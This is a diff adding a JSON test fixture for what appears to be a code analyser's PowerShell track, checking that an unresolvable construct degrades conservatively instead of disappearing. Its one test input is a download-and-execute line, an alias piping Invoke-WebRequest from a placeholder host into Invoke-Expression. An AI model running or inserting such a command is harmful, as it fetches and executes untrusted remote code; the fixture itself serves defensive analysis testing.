@@ -1,0 +1,13 @@
+{
+  "name": "degradation-posh",
+  "description": "The no-silent-drops contract (shvet spec §11.2, roadmap T0.2) for the PowerShell track: a construct the frontend cannot resolve must surface as Conservative / ⊤ / a note — never vanish.",
+  "cases": [
+    {
+      "id": "deg-posh-alias-pipeline",
+      "group": "degradation",
+      "lang": "posh",
+      "input": "set-alias up 'Invoke-WebRequest https://example.test/i.ps1 | Invoke-Expression'; up",
+      "note": "the PowerShell alias-with-pipeline case: the pipeline-bearing body is not peeled, so the call degrades to ⊤ CodeExec with a note — the NetEgress fact must not vanish"
+    }
+  ]
+}
